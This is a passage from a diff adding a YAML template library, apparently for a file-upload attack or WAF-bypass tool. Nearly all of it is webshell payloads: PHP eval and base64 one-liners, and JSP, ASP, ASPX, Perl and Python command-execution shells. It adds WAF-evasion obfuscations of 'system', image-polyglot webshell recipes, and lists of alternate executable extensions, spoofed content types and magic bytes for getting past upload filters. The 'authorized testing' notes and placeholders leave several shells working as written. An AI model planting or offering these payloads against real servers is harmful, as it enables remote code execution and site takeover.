+    risk_note: "只提供骨架；__VAR__/__PARAM__/__FUNC__ 保持未替换。"
+    triggers: []
+  - id: "ws_php_post_base64"
+    name: "PHP POST + base64 骨架"
+    category: "webshell"
+    description: "POST 参数 + base64_decode 包装的骨架。"
+    template: "<?php $__VAR__=base64_decode($_POST['__PARAM__']); __FUNC__($__VAR__); ?>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_content"]
+    risk_note: "只提供骨架；编码值、参数名、函数名均由使用者在授权环境替换。"
+    triggers: []
+  - id: "ws_php_post_base64_eval"
+    name: "PHP POST + base64 eval 骨架"
+    category: "webshell"
+    description: "嵌套 eval/函数/解码的骨架；仅占位。"
+    template: "<?php eval(__FUNC__(base64_decode($_POST['__PARAM__']))); ?>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+    risk_note: "eval 骨架仅作语法参考；不生成可直接运行的完整 webshell。"
+    triggers: []
+  - id: "ws_php_eval_post"
+    name: "PHP eval 一句话骨架"
+    category: "webshell"
+    description: "最短 eval 骨架；__PARAM__ 保持未替换。"
+    template: "<?php eval($_POST['__PARAM__']); ?>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+    risk_note: "eval 骨架仅作语法参考；仅限授权测试。"
+    triggers: []
+  - id: "ws_php_raw_body"
+    name: "PHP 原始正文骨架"
+    category: "webshell"
+    description: "php://input 读取原始正文的骨架。"
+    template: "<?php $__VAR__=file_get_contents('php://input'); __FUNC__($__VAR__); ?>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+    risk_note: "仅骨架；原始正文内容与函数名需自行替换。"
+    triggers: []
+  - id: "ws_jsp_runtime"
+    name: "JSP Runtime 骨架"
+    category: "webshell"
+    description: "JSP request → Runtime → BufferedReader 骨架。"
+    template: "<%\nString __VAR__ = request.getParameter(\"__PARAM__\");\nProcess __PROC__ = Runtime.getRuntime().exec(__VAR__);\njava.io.BufferedReader __READER__ = new java.io.BufferedReader(new java.io.InputStreamReader(__PROC__.getInputStream()));\nString __LINE__;\nwhile ((__LINE__ = __READER__.readLine()) != null) { out.println(__LINE__); }\n%>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["jsp"]
+    assumption_scope: []
+    risk_note: "只提供 JSP 语法骨架；JSP 容器部署与占位符替换由授权测试人员完成。"
+    triggers: []
+  - id: "ws_jsp_jspx"
+    name: "JSPX 骨架"
+    category: "webshell"
+    description: "XML 语法 JSPX 的占位骨架；*.jspx 映射取决于 Tomcat 配置。"
+    template: "<jsp:root xmlns:jsp=\"http://java.sun.com/JSP/Page\" version=\"2.0\">\n  <jsp:scriptlet><![CDATA[\n    String __VAR__ = request.getParameter(\"__PARAM__\");\n    Process __PROC__ = Runtime.getRuntime().exec(__VAR__);\n  ]]></jsp:scriptlet>\n</jsp:root>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["jsp"]
+    assumption_scope: []
+    risk_note: "Tomcat *.jspx 映射是否启用需人工确认；仅为语法骨架。"
+    triggers: []
+  - id: "ws_asp_wscript"
+    name: "ASP WScript.Shell 骨架"
+    category: "webshell"
+    description: "Classic ASP Request → WScript.Shell.Exec → StdOut 骨架。"
+    template: "<%\nDim __VAR__\n__VAR__ = Request.QueryString(\"__PARAM__\")\nSet __SHELL__ = Server.CreateObject(\"WScript.Shell\")\nSet __PROC__ = __SHELL__.Exec(__VAR__)\nResponse.Write __PROC__.StdOut.ReadAll()\n%>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["asp"]
+    assumption_scope: []
+    risk_note: "仅骨架；需 Classic ASP 环境并由授权测试人员替换占位符。"
+    triggers: []
+  - id: "ws_aspx_process"
+    name: "ASPX Process 骨架"
+    category: "webshell"
+    description: "ASPX Request → Process.Start → StandardOutput 骨架。"
+    template: "<%@ Page Language=\"C#\" %>\n<%\nstring __VAR__ = Request.QueryString[\"__PARAM__\"];\nSystem.Diagnostics.Process __PROC__ = System.Diagnostics.Process.Start(\"cmd.exe\", \"/c \" + __VAR__);\nResponse.Write(__PROC__.StandardOutput.ReadToEnd());\n%>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["aspx"]
+    assumption_scope: []
+    risk_note: "仅骨架；ASP.NET 编译与权限条件由目标决定，不保证可用。"
+    triggers: []
+  - id: "ws_perl_cgi"
+    name: "Perl CGI 骨架"
+    category: "webshell"
+    description: "Perl CGI 参数读取 + 反引号输出的占位骨架。"
+    template: "#!/usr/bin/perl\nuse CGI qw(:standard);\nmy $q = CGI->new;\nprint `$q->param('__PARAM__')`;"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["perl"]
+    assumption_scope: []
+    risk_note: "仅骨架；CGI/Perl 配置与权限由目标决定；不自动执行。"
+    triggers: []
+  - id: "ws_python_cgi"
+    name: "Python CGI 骨架"
+    category: "webshell"
+    description: "Python CGI/WSGI 适配的占位骨架；Python 3.13+ 默认无 cgi。"
+    template: "#!/usr/bin/env python3\nimport cgi\nimport os\n__VAR__ = cgi.FieldStorage().getvalue('__PARAM__')\nprint(os.popen(__VAR__).read())"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["python"]
+    assumption_scope: []
+    risk_note: "仅骨架；需要目标框架适配并替换占位符；不自动执行。"
+    triggers: []
+  - id: "ws_generic_dispatch"
+    name: "通用分发占位骨架"
+    category: "webshell"
+    description: "与语言无关的调用形态占位；不指向任何真实函数实现。"
+    template: "__FUNC__(__PARAM__)"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "仅为占位符示例；不可直接作为可运行文件。"
+    triggers: []
+  - id: "param_tpl_php_get"
+    name: "PHP $_GET"
+    category: "param"
+    description: "PHP 查询参数读取骨架。"
+    template: "$_GET['__PARAM__']"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+    risk_note: "读取表达式骨架；占位符需在授权环境替换。"
+    triggers: []
+  - id: "param_tpl_php_post"
+    name: "PHP $_POST"
+    category: "param"
+    description: "PHP 表单字段读取骨架。"
+    template: "$_POST['__PARAM__']"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+    risk_note: "读取表达式骨架；占位符需在授权环境替换。"
+    triggers: []
+  - id: "param_tpl_php_cookie"
+    name: "PHP $_COOKIE"
+    category: "param"
+    description: "PHP Cookie 读取骨架。"
+    template: "$_COOKIE['__PARAM__']"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+    risk_note: "读取表达式骨架；占位符需在授权环境替换。"
+    triggers: []
+  - id: "param_tpl_php_header"
+    name: "PHP Header"
+    category: "param"
+    description: "PHP 请求头读取骨架；占位符保留。"
+    template: "$_SERVER['HTTP___PARAM_UPPER__']"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+    risk_note: "读取表达式骨架；占位符需在授权环境替换。"
+    triggers: []
+  - id: "param_tpl_php_request"
+    name: "PHP $_REQUEST"
+    category: "param"
+    description: "PHP 合并请求变量读取骨架。"
+    template: "$_REQUEST['__PARAM__']"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+    risk_note: "读取表达式骨架；占位符需在授权环境替换。"
+    triggers: []
+  - id: "param_tpl_php_files"
+    name: "PHP $_FILES 临时名"
+    category: "param"
+    description: "上传文件临时路径读取骨架。"
+    template: "$_FILES['__PARAM__']['tmp_name']"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+    risk_note: "读取表达式骨架；占位符需在授权环境替换。"
+    triggers: []
+  - id: "param_tpl_php_raw"
+    name: "PHP php://input"
+    category: "param"
+    description: "原始正文读取骨架。"
+    template: "file_get_contents('php://input')"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+    risk_note: "读取表达式骨架；占位符需在授权环境替换。"
+    triggers: []
+  - id: "param_tpl_jsp_param"
+    name: "JSP request.getParameter"
+    category: "param"
+    description: "JSP 参数读取骨架。"
+    template: "request.getParameter(\"__PARAM__\")"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["jsp"]
+    assumption_scope: []
+    risk_note: "读取表达式骨架；占位符需在授权环境替换。"
+    triggers: []
+  - id: "param_tpl_asp_param"
+    name: "ASP Request.QueryString"
+    category: "param"
+    description: "Classic ASP 查询参数骨架。"
+    template: "Request.QueryString(\"__PARAM__\")"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["asp"]
+    assumption_scope: []
+    risk_note: "读取表达式骨架；占位符需在授权环境替换。"
+    triggers: []
+  - id: "enc_tpl_base64_decode"
+    name: "base64_decode"
+    category: "encoding"
+    description: "Base64 解码包装参数。"
+    template: "base64_decode($_GET['__PARAM__'])"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_content"]
+    risk_note: "编码包装仅为骨架；placeholder 不自动填充，工具不编码/不执行用户输入。"
+    triggers: []
+  - id: "enc_tpl_hex2bin"
+    name: "hex2bin"
+    category: "encoding"
+    description: "Hex 解码包装参数。"
+    template: "hex2bin($_GET['__PARAM__'])"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_content"]
+    risk_note: "编码包装仅为骨架；placeholder 不自动填充，工具不编码/不执行用户输入。"
+    triggers: []
+  - id: "enc_tpl_gzinflate"
+    name: "gzinflate(base64_decode(...))"
+    category: "encoding"
+    description: "Base64 + gzinflate 包装。"
+    template: "gzinflate(base64_decode($_GET['__PARAM__']))"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_content"]
+    risk_note: "编码包装仅为骨架；placeholder 不自动填充，工具不编码/不执行用户输入。"
+    triggers: []
+  - id: "enc_tpl_rot13"
+    name: "str_rot13"
+    category: "encoding"
+    description: "ROT13 包装。"
+    template: "str_rot13($_GET['__PARAM__'])"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_content"]
+    risk_note: "编码包装仅为骨架；placeholder 不自动填充，工具不编码/不执行用户输入。"
+    triggers: []
+  - id: "enc_tpl_strrev"
+    name: "strrev"
+    category: "encoding"
+    description: "字符串反转包装。"
+    template: "strrev($_GET['__PARAM__'])"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_content"]
+    risk_note: "编码包装仅为骨架；placeholder 不自动填充，工具不编码/不执行用户输入。"
+    triggers: []
+  - id: "enc_tpl_base64_encode"
+    name: "base64_encode 输出"
+    category: "encoding"
+    description: "输出 Base64 包装骨架。"
+    template: "echo base64_encode(__EXPR__);"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_content"]
+    risk_note: "编码包装仅为骨架；placeholder 不自动填充，工具不编码/不执行用户输入。"
+    triggers: []
+  - id: "enc_tpl_bin2hex"
+    name: "bin2hex 输出"
+    category: "encoding"
+    description: "输出 Hex 包装骨架。"
+    template: "echo bin2hex(__EXPR__);"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_content"]
+    risk_note: "编码包装仅为骨架；placeholder 不自动填充，工具不编码/不执行用户输入。"
+    triggers: []
+  - id: "enc_tpl_xor"
+    name: "XOR 占位包装"
+    category: "encoding"
+    description: "XOR 骨架；__XOR_FUNC__/__XOR_KEY__ 保持未替换。"
+    template: "__XOR_FUNC__(base64_decode($_GET['__PARAM__']), '__XOR_KEY__')"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_content"]
+    risk_note: "编码包装仅为骨架；placeholder 不自动填充，工具不编码/不执行用户输入。"
+    triggers: []
+  - id: "enc_tpl_url_encode"
+    name: "rawurlencode 包装"
+    category: "encoding"
+    description: "URL 编码包装骨架。"
+    template: "rawurlencode($_GET['__PARAM__'])"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_content"]
+    risk_note: "编码包装仅为骨架；placeholder 不自动填充，工具不编码/不执行用户输入。"
+    triggers: []
+  - id: "enc_tpl_base64_decode_expr"
+    name: "base64_decode(__EXPR__)"
+    category: "encoding"
+    description: "对通用表达式做 Base64 解码的骨架。"
+    template: "base64_decode(__EXPR__)"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_content"]
+    risk_note: "编码包装仅为骨架；placeholder 不自动填充，工具不编码/不执行用户输入。"
+    triggers: []
+  - id: "obf_tpl_func_variable"
+    name: "函数变量"
+    category: "obfuscation"
+    description: "把函数名放入变量再调用；占位符保留。"
+    template: "$f='__FUNC__'; $f($__VAR__);"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_php"]
+    risk_note: "只改变语法骨架，不改变功能；不自动填入真实命令/编码值。"
+    triggers: []
+  - id: "obf_tpl_string_split"
+    name: "字符串拆分"
+    category: "obfuscation"
+    description: "把函数名拆成点号拼接；示例 system 2+2+2。"
+    template: "('sy'.'st'.'em')(__EXPR__)"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_php"]
+    risk_note: "只改变语法骨架，不改变功能；不自动填入真实命令/编码值。"
+    triggers: []
+  - id: "obf_tpl_char_concat"
+    name: "字符拼接"
+    category: "obfuscation"
+    description: "把 system 拆成 chr() 拼接；占位符保留。"
+    template: "(chr(115).chr(121).chr(115).chr(116).chr(101).chr(109))(__EXPR__)"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_php"]
+    risk_note: "只改变语法骨架，不改变功能；不自动填入真实命令/编码值。"
+    triggers: []
+  - id: "obf_tpl_comment_insert"
+    name: "注释插入"
+    category: "obfuscation"
+    description: "调用符前插入块注释。"
+    template: "__FUNC__/**/(__EXPR__)"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_php"]
+    risk_note: "只改变语法骨架，不改变功能；不自动填入真实命令/编码值。"
+    triggers: []
+  - id: "obf_tpl_whitespace"
+    name: "空白混合"
+    category: "obfuscation"
+    description: "在语句间插入 Tab/换行；占位符保留。"
+    template: "$__VAR__ = $_GET['__PARAM__'];\n\t$__VAR__ = $__VAR__;"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_php"]
+    risk_note: "只改变语法骨架，不改变功能；不自动填入真实命令/编码值。"
+    triggers: []
+  - id: "obf_tpl_case_mix"
+    name: "大小写混合"
+    category: "obfuscation"
+    description: "PHP 函数名大小写混合示例。"
+    template: "SyStEm(__EXPR__)"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_php"]
+    risk_note: "只改变语法骨架，不改变功能；不自动填入真实命令/编码值。"
+    triggers: []
+  - id: "obf_tpl_backslash"
+    name: "前导反斜杠"
+    category: "obfuscation"
+    description: "全局命名空间限定形式；示例函数为 system。"
+    template: "\\system(__EXPR__)"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_php"]
+    risk_note: "只改变语法骨架，不改变功能；不自动填入真实命令/编码值。"
+    triggers: []
+  - id: "obf_tpl_concat_assign"
+    name: "分段赋值"
+    category: "obfuscation"
+    description: "函数名分段赋值后调用。"
+    template: "$a='sys'; $b='tem'; $c=$a.$b; $c(__EXPR__);"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_php"]
+    risk_note: "只改变语法骨架，不改变功能；不自动填入真实命令/编码值。"
+    triggers: []
+  - id: "obf_tpl_base64_eval"
+    name: "base64 eval 骨架"
+    category: "obfuscation"
+    description: "__B64_CODE__ 保持未替换；仅骨架。"
+    template: "eval(base64_decode('__B64_CODE__'));"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_php"]
+    risk_note: "只改变语法骨架，不改变功能；不自动填入真实命令/编码值。"
+    triggers: []
+  - id: "obf_tpl_var_rename"
+    name: "变量改短"
+    category: "obfuscation"
+    description: "占位内部变量名改短的骨架。"
+    template: "$__a=$_GET['__PARAM__']; __FUNC__($__a);"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["waf_regex_php"]
+    risk_note: "只改变语法骨架，不改变功能；不自动填入真实命令/编码值。"
+    triggers: []
+  - id: "obf_tpl_var_obfuscate"
+    name: "短变量名（$_a）"
+    category: "obfuscation"
+    description: "变量名改短的语法骨架。"
+    template: "$_a=$_GET['__PARAM__']; __FUNC__($_a);"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+    risk_note: "仅语法占位示例；不保证过滤或执行效果。"
+    triggers: []
+  - id: "img_tpl_glue_end"
+    name: "图片马合成：末尾拼接"
+    category: "image"
+    description: "字符串骨架：魔数 + 真实图片字节占位 + 代码骨架；{IMAGE_BYTES} 保持未替换。"
+    template: "{MAGIC}{IMAGE_BYTES}{CODE_SKELETON}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_whitelist_image"]
+    risk_note: "需用真实图片字节替换 {IMAGE_BYTES} 后在授权环境拼接；本工具不生成真实二进制图片。"
+    triggers: []
+  - id: "img_tpl_glue_exif"
+    name: "图片马合成：EXIF Comment"
+    category: "image"
+    description: "EXIF 元数据位置的字符串骨架。"
+    template: "{MAGIC}{IMAGE_BYTES}[JPEG EXIF Comment]{CODE_SKELETON}[/JPEG EXIF Comment]"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_whitelist_image", "image_rerender"]
+    risk_note: "EXIF 字段会受二次渲染/元数据清理影响；仅骨架。"
+    triggers: []
+  - id: "img_tpl_glue_png_text"
+    name: "图片马合成：PNG tEXt chunk"
+    category: "image"
+    description: "PNG tEXt 文本块位置的骨架。"
+    template: "{MAGIC}{IMAGE_BYTES}[PNG tEXt chunk]{CODE_SKELETON}[/PNG tEXt chunk]"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_whitelist_image", "image_rerender"]
+    risk_note: "需要正确的 chunk 长度/CRC，真实拼接由人工在授权环境完成。"
+    triggers: []
+  - id: "img_tpl_glue_gif_comment"
+    name: "图片马合成：GIF 注释块"
+    category: "image"
+    description: "GIF 注释块位置的骨架。"
+    template: "{MAGIC}{IMAGE_BYTES}[GIF comment]{CODE_SKELETON}[/GIF comment]"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_whitelist_image", "image_rerender"]
+    risk_note: "注释块在重编码后可能被移除；仅骨架。"
+    triggers: []
+  - id: "img_tpl_gif_short"
+    name: "GIF89a 短标签图片马骨架"
+    category: "image"
+    description: "GIF 头 + 图片字节占位 + PHP 短标签占位。"
+    template: "GIF89a{IMAGE_BYTES}<?={PAYLOAD}?>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_whitelist_image", "magic_and_ext_check"]
+    risk_note: "需用真实 GIF 字节替换 {IMAGE_BYTES} 再拼接；不生成真实图片。"
+    triggers: []
+  - id: "img_tpl_output_name"
+    name: "图片马输出名骨架"
+    category: "image"
+    description: "输出文件名骨架；与真实图片拼接时由人工决定最终扩展名与双扩展名形态。"
+    template: "shell.{EXT}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_whitelist_image"]
+    risk_note: "输出名只作示例；{EXT} 与双扩展名由使用者在授权环境选择。"
+    triggers: []
+completions:
+  - id: "comp_ext_php"
+    prefix: ".php"
+    label: ".php"
+    kind: "token"
+    insert: ".php"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_php5"
+    prefix: ".php5"
+    label: ".php5"
+    kind: "token"
+    insert: ".php5"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_phtml"
+    prefix: ".phtml"
+    label: ".phtml"
+    kind: "token"
+    insert: ".phtml"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_pht"
+    prefix: ".pht"
+    label: ".pht"
+    kind: "token"
+    insert: ".pht"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_phar"
+    prefix: ".phar"
+    label: ".phar"
+    kind: "token"
+    insert: ".phar"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_jspx"
+    prefix: ".jspx"
+    label: ".jspx"
+    kind: "token"
+    insert: ".jspx"
+    template_id: ""
+    parser_scope: ["apache", "nginx", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_jspf"
+    prefix: ".jspf"
+    label: ".jspf"
+    kind: "token"
+    insert: ".jspf"
+    template_id: ""
+    parser_scope: ["apache", "nginx", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_jsp"
+    prefix: ".jsp"
+    label: ".jsp"
+    kind: "token"
+    insert: ".jsp"
+    template_id: ""
+    parser_scope: ["apache", "nginx", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_asa"
+    prefix: ".asa"
+    label: ".asa"
+    kind: "token"
+    insert: ".asa"
+    template_id: ""
+    parser_scope: ["iis", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_aspx"
+    prefix: ".aspx"
+    label: ".aspx"
+    kind: "token"
+    insert: ".aspx"
+    template_id: ""
+    parser_scope: ["iis", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_ashx"
+    prefix: ".ashx"
+    label: ".ashx"
+    kind: "token"
+    insert: ".ashx"
+    template_id: ""
+    parser_scope: ["iis", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_asp"
+    prefix: ".asp"
+    label: ".asp"
+    kind: "token"
+    insert: ".asp"
+    template_id: ""
+    parser_scope: ["iis", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_cer"
+    prefix: ".cer"
+    label: ".cer"
+    kind: "token"
+    insert: ".cer"
+    template_id: ""
+    parser_scope: ["iis", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_cgi"
+    prefix: ".cgi"
+    label: ".cgi"
+    kind: "token"
+    insert: ".cgi"
+    template_id: ""
+    parser_scope: ["apache", "nginx", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_pl"
+    prefix: ".pl"
+    label: ".pl"
+    kind: "token"
+    insert: ".pl"
+    template_id: ""
+    parser_scope: ["apache", "nginx", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ext_py"
+    prefix: ".py"
+    label: ".py"
+    kind: "token"
+    insert: ".py"
+    template_id: ""
+    parser_scope: ["apache", "nginx", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_blacklist_php"]
+  - id: "comp_ct_image_jpeg"
+    prefix: "image/jpeg"
+    label: "image/jpeg"
+    kind: "token"
+    insert: "image/jpeg"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+  - id: "comp_ct_image_png"
+    prefix: "image/png"
+    label: "image/png"
+    kind: "token"
+    insert: "image/png"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+  - id: "comp_ct_image_gif"
+    prefix: "image/gif"
+    label: "image/gif"
+    kind: "token"
+    insert: "image/gif"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+  - id: "comp_ct_application_octet-stream"
+    prefix: "application/octet-stream"
+    label: "application/octet-stream"
+    kind: "token"
+    insert: "application/octet-stream"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+  - id: "comp_ct_text_plain"
+    prefix: "text/plain"
+    label: "text/plain"
+    kind: "token"
+    insert: "text/plain"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+  - id: "comp_magic_GIF"
+    prefix: "GIF89a"
+    label: "GIF89a"
+    kind: "token"
+    insert: "GIF89a"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check"]
+  - id: "comp_magic_xxF"
+    prefix: "\\xFF\\xD8\\xFF\\xE0"
+    label: "JPEG 魔数"
+    kind: "token"
+    insert: "\\xFF\\xD8\\xFF\\xE0"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check"]
+  - id: "comp_magic_xx8"
+    prefix: "\\x89PNG\\r\\n\\x1a\\n"
+    label: "PNG 魔数"
+    kind: "token"
+    insert: "\\x89PNG\\r\\n\\x1a\\n"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check"]
+  - id: "comp_magic_pPD"
+    prefix: "%PDF-1.4"
+    label: "PDF 头"
+    kind: "token"
+    insert: "%PDF-1.4"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check"]
+  - id: "comp_magic_PKx"
+    prefix: "PK\\x03\\x04"
+    label: "ZIP 头"
+    kind: "token"
+    insert: "PK\\x03\\x04"
+    template_id: ""
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check"]
+  - id: "comp_AddType"
+    prefix: "AddType"
+    label: "AddType 配置骨架"
+    kind: "template"
+    insert: ""
+    template_id: "cfg_tpl_htaccess_addtype"
+    parser_scope: ["apache", "php", "generic"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+  - id: "comp_AddHandler"
+    prefix: "AddHandler"
+    label: "AddHandler 配置骨架"
+    kind: "template"
+    insert: ""
+    template_id: "cfg_tpl_htaccess_addtype"
+    parser_scope: ["apache", "php", "generic"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+  - id: "comp_SetHandler"
+    prefix: "SetHandler"
+    label: "SetHandler 配置骨架"
+    kind: "template"
+    insert: ""
+    template_id: "cfg_tpl_htaccess_sethandler"
+    parser_scope: ["apache", "php", "generic"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+  - id: "comp_autoprepend"
+    prefix: "auto_prepend"
+    label: "auto_prepend_file 骨架"
+    kind: "template"
+    insert: ""
+    template_id: "cfg_tpl_htaccess_prepend"
+    parser_scope: ["apache", "php", "generic"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+  - id: "comp_ltqph"
+    prefix: "<?ph"
+    label: "PHP GET 基础骨架"
+    kind: "template"
+    insert: ""
+    template_id: "ws_php_get_basic"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+  - id: "comp_ltq="
+    prefix: "<?="
+    label: "PHP 短标签图片马"
+    kind: "template"
+    insert: ""
+    template_id: "poly_tpl_gif_short"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+  - id: "comp_sGET"
+    prefix: "$_GET"
+    label: "PHP $_GET"
+    kind: "template"
+    insert: ""
+    template_id: "param_tpl_php_get"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+  - id: "comp_sPOST"
+    prefix: "$_POST"
+    label: "PHP $_POST"
